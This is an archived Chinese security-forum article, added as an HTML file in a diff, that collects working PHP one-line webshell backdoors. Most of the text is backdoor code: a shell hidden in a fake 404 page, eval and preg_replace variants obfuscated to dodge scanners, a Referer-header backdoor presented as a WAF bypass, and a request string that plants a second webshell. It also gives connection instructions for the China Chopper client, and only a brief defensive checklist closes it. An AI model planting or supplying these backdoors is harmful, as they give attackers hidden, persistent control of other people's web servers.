@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>那些强悍的PHP一句话后门</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>那些强悍的PHP一句话后门</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2013-05-10 16:56:05
+
+<br>
+
+浏览：18255
+
+&nbsp;&nbsp;
+
+评论：47
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">那些强悍的PHP一句话后门</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-10 16:56:05</span>
+<span class="meta_comments"><a href="articles-22799.html#comments">47</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">18255</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">From:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oooceo.com%2Fsecurity%2Fphp-word%2F" target="_blank">http://www.oooceo.com/security/php-word/</a><br>
+<br>
+<font color="Green">我们以一个学习的心态来对待这些PHP后门程序，很多PHP后门代码让我们看到程序员们是多么的用心良苦。</font><br>
+<br>
+这类后门让网站、服务器管理员很是头疼，经常要换着方法进行各种检测，而很多新出现的编写技术，用普通的检测方法是没法发现并处理的。今天我们细数一些有意思的PHP一句话木马。<br>
+<br>
+<strong>利用404页面隐藏PHP小马：</strong><div id="code0"><pre><code class="php">&lt;!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN"&gt;<br>
+&lt;html&gt;&lt;head&gt;<br>
+&lt;title&gt;404 Not Found&lt;/title&gt;<br>
+&lt;/head&gt;&lt;body&gt;<br>
+&lt;h1&gt;Not Found&lt;/h1&gt;<br>
+&lt;p&gt;The requested URL was not found on this server.&lt;/p&gt;<br>
+&lt;/body&gt;&lt;/html&gt;<br>
+&lt;?php<br>
+@preg_replace("/[pageerror]/e",$_POST['error'],"saft");<br>
+header('HTTP/1.1 404 Not Found');<br>
+?&gt;</code></pre></div>404页面是网站常用的文件，一般建议好后很少有人会去对它进行检查修改，这时我们可以利用这一点进行隐藏后门。<br>
+<br>
+<strong>无特征隐藏PHP一句话：</strong><div id="code1"><pre><code class="php">&lt;?php<br>
+session_start();<br>
+$_POST['code'] &amp;&amp; $_SESSION['theCode'] = trim($_POST['code']);<br>
+$_SESSION['theCode']&amp;&amp;preg_replace('\'a\'eis','e'.'v'.'a'.'l'.'(base64_decode($_SESSION[\'theCode\']))','a');</code></pre></div>将$_POST['code']的内容赋值给$_SESSION['theCode']，然后执行$_SESSION['theCode']，亮点是没有特征码。用扫描工具来检查代码的话，是不会报警的，达到目的了。<br>
+<br>
+<strong>超级隐蔽的PHP后门：</strong><div id="code2"><pre><code class="php">&lt;?php $_GET[a]($_GET[ b]);?&gt;</code></pre></div>仅用GET函数就构成了木马；<br>
+<br>
+利用方法：<br>
+<br>
+?a=assert&amp;b=${fputs%28fopen%28base64_decode%28Yy5waHA%29,w%29,base64_decode%28PD9waHAgQGV2YWwoJF9QT1NUW2NdKTsgPz4x%29%29};<br>
+<br>
+执行后当前目录生成c.php一句话木马，当传参a为eval时会报错木马生成失败，为assert时同样报错，但会生成木马，真可谓不可小视，简简单单的一句话，被延伸到这般应用。<br>
+<br>
+<strong>层级请求，编码运行PHP后门：</strong><br>
+此方法用两个文件实现，文件1<div id="code3"><pre><code class="php">&lt;?php<br>
+//1.php<br>
+header('Content-type:text/html;charset=utf-8');<br>
+parse_str($_SERVER['HTTP_REFERER'], $a);<br>
+if(reset($a) == '10' &amp;&amp; count($a) == 9) {<br>
+&nbsp; &nbsp;eval(base64_decode(str_replace(" ", "+", implode(array_slice($a, 6)))));<br>
+}</code></pre></div>文件2<div id="code4"><pre><code class="php">&lt;?php<br>
+//2.php<br>
+header('Content-type:text/html;charset=utf-8');<br>
+//要执行的代码<br>
+$code = &lt;&lt;&lt;CODE<br>
+phpinfo();<br>
+CODE;<br>
+//进行base64编码<br>
+$code = base64_encode($code);<br>
+//构造referer字符串<br>
+$referer = "a=10&amp;b=ab&amp;c=34&amp;d=re&amp;e=32&amp;f=km&amp;g={$code}&amp;h=&amp;i=";<br>
+//后门url<br>
+$url = 'http://localhost/test1/1.php';<br>
+$ch = curl_init();<br>
+$options = array(<br>
+&nbsp; &nbsp; CURLOPT_URL =&gt; $url,<br>
+&nbsp; &nbsp; CURLOPT_HEADER =&gt; FALSE,<br>
+&nbsp; &nbsp; CURLOPT_RETURNTRANSFER =&gt; TRUE,<br>
+&nbsp; &nbsp; CURLOPT_REFERER =&gt; $referer<br>
+);<br>
+curl_setopt_array($ch, $options);<br>
+echo curl_exec($ch);</code></pre></div>通过HTTP请求中的HTTP_REFERER来运行经过base64编码的代码，来达到后门的效果，一般waf对referer这些检测要松一点，或者没有检测。用这个思路bypass waf不错。<br>
+<br>
+<strong>PHP后门生成工具weevely</strong><br>
+<br>
+weevely是一款针对PHP的webshell的自由软件，可用于模拟一个类似于telnet的连接shell，weevely通常用于web程序的漏洞利用，隐藏后门或者使用类似telnet的方式来代替web 页面式的管理，weevely生成的服务器端php代码是经过了base64编码的，所以可以骗过主流的杀毒软件和IDS，上传服务器端代码后通常可以通过weevely直接运行。<br>
+<br>
+weevely所生成的PHP后门所使用的方法是现在比较主流的base64加密结合字符串变形技术，后门中所使用的函数均是常用的字符串处理函数，被作为检查规则的eval，system等函数都不会直接出现在代码中，从而可以致使后门文件绕过后门查找工具的检查。使用暗组的Web后门查杀工具进行扫描，结果显示该文件无任何威胁。<br>
+<br>
+以上是大概介绍下边是截图，相关使用方法亦家就不在这介绍了，简单的科普一下。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130510165854938afdb9563e16.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130510165854938afdb9563e16.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+三个变形的一句话PHP木马<br>
+第一个<div id="code5"><pre><code class="php">&lt;?php ($_=@$_GET[2]).@$_($_POST[1])?&gt;</code></pre></div>在菜刀里写http://site/1.php?2=assert密码是1<br>
+<br>
+第二个<div id="code6"><pre><code class="php">&lt;?php<br>
+$_="";<br>
+$_[+""]='';<br>
+$_="$_"."";<br>
+$_=($_[+""]|"").($_[+""]|"").($_[+""]^"");<br>
+?&gt;<br>
+&lt;?php ${'_'.$_}['_'](${'_'.$_}['__']);?&gt;</code></pre></div>在菜刀里写http://site/2.php?_=assert&amp;__=eval($_POST['pass']) 密码是pass。如果你用菜刀的附加数据的话更隐蔽，或者用其它注射工具也可以，因为是post提交的。<br>
+<br>
+第三个<div id="code7"><pre><code class="php">($b4dboy = $_POST['b4dboy']) &amp;&amp; @preg_replace('/ad/e','@'.str_rot13('riny').'($b4dboy)', 'add');</code></pre></div>str_rot13(‘riny’)即编码后的eval，完全避开了关键字，又不失效果，让人吐血！<br>
+<br>
+<strong>最后列几个高级的PHP一句话木马后门：</strong><br>
+<br>
+1、<div id="code8"><pre><code class="php">$hh = "p"."r"."e"."g"."_"."r"."e"."p"."l"."a"."c"."e";<br>
+$hh("/[discuz]/e",$_POST['h'],"Access");</code></pre></div>//菜刀一句话<br>
+2、<div id="code9"><pre><code class="php">$filename=$_GET['xbid'];<br>
+include ($filename);</code></pre></div>//危险的include函数，直接编译任何文件为php格式运行<br>
+3、<div id="code10"><pre><code class="php">$reg="c"."o"."p"."y";<br>
+$reg($_FILES[MyFile][tmp_name],$_FILES[MyFile][name]);</code></pre></div>//重命名任何文件<br>
+4、<div id="code11"><pre><code class="php">$gzid = "p"."r"."e"."g"."_"."r"."e"."p"."l"."a"."c"."e";<br>
+$gzid("/[discuz]/e",$_POST['h'],"Access");</code></pre></div>//菜刀一句话<br>
+5、<div id="code12"><pre><code class="php">include ($uid);</code></pre></div>//危险的include函数，直接编译任何文件为php格式运行，POST <a href="https://www.t00ls.com/" target="_blank">www.xxx.com/index.php?uid=/home/www/bbs/image.gi</a> f<br>
+//gif插一句话<br>
+6、典型一句话<br>
+程序后门代码<div id="code13"><pre><code class="php">&lt;?php eval_r($_POST[sb])?&gt;</code></pre></div>程序代码<div id="code14"><pre><code class="php">&lt;?php @eval_r($_POST[sb])?&gt;</code></pre></div>//容错代码<br>
+程序代码<div id="code15"><pre><code class="php">&lt;?php assert($_POST[sb]);?&gt;</code></pre></div>//使用lanker一句话客户端的专家模式执行相关的php语句<br>
+程序代码<div id="code16"><pre><code class="php">&lt;?$_POST['sa']($_POST['sb']);?&gt;</code></pre></div>程序代码<div id="code17"><pre><code class="php">&lt;?$_POST['sa']($_POST['sb'],$_POST['sc'])?&gt;</code></pre></div>程序代码<div id="code18"><pre><code class="php">&lt;?php<br>
+@preg_replace("/[email]/e",$_POST['h'],"error");<br>
+?&gt;</code></pre></div>//使用这个后,使用菜刀一句话客户端在配置连接的时候在"配置"一栏输入<br>
+程序代码<div id="code19"><pre><code class="php">&lt;O&gt;h=@eval_r($_POST1);&lt;/O&gt;</code></pre></div>程序代码<div id="code20"><pre><code class="php">&lt;script language="php"&gt;@eval_r($_POST[sb])&lt;/script&gt;</code></pre></div>//绕过&lt;?限制的一句话<br>
+<br>
+综上，这些PHP一句话后门可谓五脏俱全，一不小心您肯定中招了，而我们今天这篇文章的重中之重在哪呢？重点就在下边的总结!<br>
+<br>
+如何应对PHP一句话后门：<br>
+<br>
+我们强调几个关键点，看这文章的你相信不是门外汉，我也就不啰嗦了：<br>
+<br>
+<div class="quote"><blockquote>1，对PHP程序编写要有安全意识<br>
+2，服务器日志文件要经常看，经常备份<br>
+3，对每个站点进行严格的权限分配<br>
+4，对动态文件及目录经常批量安全审查<br>
+5，学会如何进行手工杀毒《即行为判断查杀》<br>
+6，时刻关注，或渗入活跃的网络安全营地<br>
+7，对服务器环境层级化处理，哪怕一个函数也可做规则</blockquote></div><br>
+
+<br>
+我们认为当管理的站点多了，数据量大时，我们应合理应用一些辅助工具，但不应完全依赖这些工具，技术是时刻在更新进步的，最为重要的是你应学会和理解，编写这些强悍后门的人所处思维，角色上的换位可为你带来更大的进步。 </div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
